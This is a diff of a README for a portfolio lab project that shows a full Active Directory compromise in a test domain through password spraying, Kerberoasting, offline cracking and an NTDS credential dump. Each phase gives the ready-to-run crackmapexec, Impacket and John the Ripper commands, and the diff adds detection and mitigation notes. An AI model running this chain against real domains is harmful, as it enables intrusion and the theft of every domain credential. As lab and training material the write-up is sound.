@@ -6,7 +6,29 @@
 
 This project demonstrates a full Active Directory attack chain from initial access to complete domain compromise using Kerberoasting.
 
-The lab simulates a real-world red team scenario where weak credentials and misconfigured service accounts are exploited.
+The lab simulates a real-world red team scenario where weak credentials and misconfigured service accounts are exploited to escalate privileges.
+
+---
+
+## 🔄 Attack Flow
+
+Low Privileged User
+⬇
+Password Spraying
+⬇
+User Enumeration
+⬇
+SPN Discovery
+⬇
+Kerberoasting (TGS Extraction)
+⬇
+Offline Password Cracking
+⬇
+Service Account Compromise
+⬇
+Privilege Escalation
+⬇
+Domain Compromise (NTDS Dump)
 
 ---
 
@@ -17,7 +39,7 @@ The lab simulates a real-world red team scenario where weak credentials and misc
 * Domain Controller: Windows Server 2022
 * Domain: corp.local
 * Attacker Machine: Kali Linux
-* Tools: CrackMapExec, Impacket, John the Ripper
+* Tools: Impacket, CrackMapExec, John the Ripper
 
 ---
 
@@ -29,36 +51,31 @@ The lab simulates a real-world red team scenario where weak credentials and misc
 
 ---
 
-### 👤 Domain Configuration
+### 👤 Domain Users
 
-* Users:
-
-  * john (low privilege)
-  * svc_account (service account with SPN)
+* john → Low privilege user
+* svc_account → Service account (SPN enabled)
 
 ---
 
-### 📸 Setup Screenshots
-
+📸 Setup Screenshots:
 `Screenshots/Phase-0-Lab-Setup/`
 
 ---
 
-## ⚔️ Attack Chain
+## ⚔️ Attack Phases
 
 ---
 
 ### 🔹 Phase 1: Initial Access (Password Spraying)
 
-Used password spraying to identify valid credentials.
-
 ```bash
 crackmapexec smb 192.168.10.10 -u users.txt -p Password123 --continue-on-success
 ```
 
-✅ Valid credentials:
+✅ Valid Credentials:
 
-```plaintext
+```
 corp.local\john : Password123
 ```
 
@@ -68,15 +85,13 @@ corp.local\john : Password123
 
 ### 🔹 Phase 2: Enumeration
 
-Enumerated domain users via LDAP.
-
 ```bash
 impacket-GetADUsers corp.local/john:Password123 -dc-ip 192.168.10.10 -all
 ```
 
-🔍 Identified:
+🔍 Identified service account:
 
-* svc_account (service account)
+* svc_account
 
 📸 `Screenshots/Phase-2-Enumeration/`
 
@@ -84,15 +99,13 @@ impacket-GetADUsers corp.local/john:Password123 -dc-ip 192.168.10.10 -all
 
 ### 🔹 Phase 3: Kerberoasting
 
-Extracted Kerberos service ticket for service account.
-
 ```bash
 impacket-GetUserSPNs corp.local/john:Password123 -dc-ip 192.168.10.10 -request
 ```
 
-💥 Extracted:
+💥 Extracted Kerberos TGS hash:
 
-```plaintext
+```
 $krb5tgs$23$svc_account$...
 ```
 
@@ -102,15 +115,13 @@ $krb5tgs$23$svc_account$...
 
 ### 🔹 Phase 4: Password Cracking
 
-Cracked the Kerberos hash offline.
-
 ```bash
 john --format=krb5tgs hash.txt
 ```
 
-✅ Result:
+✅ Cracked Credentials:
 
-```plaintext
+```
 svc_account : Service@123
 ```
 
@@ -120,19 +131,18 @@ svc_account : Service@123
 
 ### 🔹 Phase 5: Post-Exploitation
 
-Validated credentials and enumerated access.
-
 ```bash
 crackmapexec smb 192.168.10.10 -u svc_account -p 'Service@123'
 ```
+
+✔ Valid access confirmed
+✔ SMB shares enumerated
 
 📸 `Screenshots/Phase-5-Post-Exploitation/`
 
 ---
 
 ### 🔹 Phase 6: Privilege Escalation & Domain Compromise
-
-Simulated misconfiguration by granting admin privileges.
 
 ```bash
 impacket-secretsdump corp.local/svc_account:'Service@123'@192.168.10.10
@@ -141,46 +151,60 @@ impacket-secretsdump corp.local/svc_account:'Service@123'@192.168.10.10
 💀 Extracted:
 
 * Administrator hash
-* All domain credentials
+* Domain user hashes
+* NTDS.dit data
 
 📸 `Screenshots/Phase-6-Privilege-Escalation/`
+
+---
+
+## 🎯 Attacker Perspective
+
+From a low-privileged domain user, I was able to:
+
+* Identify a service account with an SPN
+* Extract its Kerberos ticket
+* Crack the password offline
+* Gain authenticated access
+* Escalate privileges to Domain Admin
+* Dump all domain credentials
 
 ---
 
 ## 💥 Impact
 
 * Full Active Directory compromise
-* Credential exposure for all users
-* Potential lateral movement and persistence
+* Credential exposure across domain
+* Potential for lateral movement & persistence
+* Complete control over domain resources
 
 ---
 
 ## 🛡️ Detection & Mitigation
 
-### 🔍 Detection
+### 🚨 Detection
 
-* Monitor Event ID 4769 (Kerberos TGS requests)
+* Monitor Event ID **4769** (Kerberos TGS requests)
 * Detect abnormal spikes in ticket requests
-* Identify unusual SPN access patterns
+* Identify unusual service account usage
+* Monitor failed/suspicious authentication attempts
 
 ---
 
 ### 🛑 Mitigation
 
-* Use Group Managed Service Accounts (gMSA)
-* Enforce strong passwords (20+ chars)
+* Use **Group Managed Service Accounts (gMSA)**
+* Enforce strong passwords (20+ characters)
+* Rotate service account credentials regularly
 * Remove unnecessary SPNs
-* Apply least privilege
-* Disable RC4 and enforce AES
+* Apply least privilege principles
+* Disable RC4 encryption (enforce AES)
 
 ---
 
-## 🧠 Key Learnings
+## 💼 Why This Project Matters
 
-* Kerberoasting exploits ticketing, not authentication
-* Offline cracking avoids lockouts
-* Service accounts are high-value targets
-* Privilege escalation is often required
+This project demonstrates practical, hands-on experience with real-world Active Directory attack techniques used in red team engagements, along with defensive considerations.
 
 ---
 
@@ -188,11 +212,11 @@ impacket-secretsdump corp.local/svc_account:'Service@123'@192.168.10.10
 
 * Pass-the-Hash attacks
 * BloodHound attack path analysis
-* Golden Ticket attacks
-* Persistence techniques
+* Lateral movement techniques
+* Persistence mechanisms
 
 ---
 
 ## 🧑‍💻 Author
 
-Cybe07
+cybe07
